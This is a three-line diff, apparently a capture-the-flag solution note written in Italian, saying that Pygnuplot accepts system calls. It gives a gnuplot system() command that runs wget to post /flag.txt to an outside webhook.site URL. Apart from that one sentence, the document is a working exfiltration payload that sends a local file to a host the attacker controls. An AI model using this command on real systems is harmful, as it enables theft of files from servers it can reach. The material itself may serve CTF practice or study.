@@ -1,0 +1,3 @@
+Pygnuplot accetta chiamate a system e quindi uso wget per mandarmi il file
+
+system("wget --post-file /flag.txt https://webhook.site/cef0c658-4339-4666-b0b2-40642d1766ae")
